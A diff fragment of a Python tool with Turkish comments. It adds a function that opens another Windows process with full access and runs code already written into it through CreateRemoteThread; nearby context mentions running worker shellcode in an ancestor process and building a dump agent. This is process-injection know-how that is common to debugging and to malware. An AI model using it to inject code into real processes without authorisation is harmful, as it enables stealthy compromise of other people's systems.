@@ -790,6 +790,26 @@ def build_dump_agent(src_addr, size, path_str, api):
     return code + path_bytes, path_off
 
 
+def run_code_at(pid, addr, timeout_ms=10000):
+    """Hedef surecte ZATEN yazili olan bir adresteki kodu calistirir."""
+    k = mm._kernel()
+    h = k.OpenProcess(mm.PROCESS_ALL_ACCESS, False, pid)
+    if not h:
+        raise BridgeError(f"OpenProcess({pid}) basarisiz: {ctypes.get_last_error()}")
+    try:
+        tid = wintypes.DWORD(0)
+        ht = k.CreateRemoteThread(h, None, 0, ctypes.c_void_p(addr), None, 0,
+                                 ctypes.byref(tid))
+        if not ht:
+            raise BridgeError(f"CreateRemoteThread basarisiz: "
+                              f"{ctypes.get_last_error()}")
+        k.WaitForSingleObject(ht, timeout_ms)
+        k.CloseHandle(ht)
+        return True
+    finally:
+        k.CloseHandle(h)
+
+
 def start_worker_in_ancestor(ancestor_pid, worker_addr):
     """Atas surecte worker shellcode'unu bir is parcaciginda calistirir."""
     k = mm._kernel()
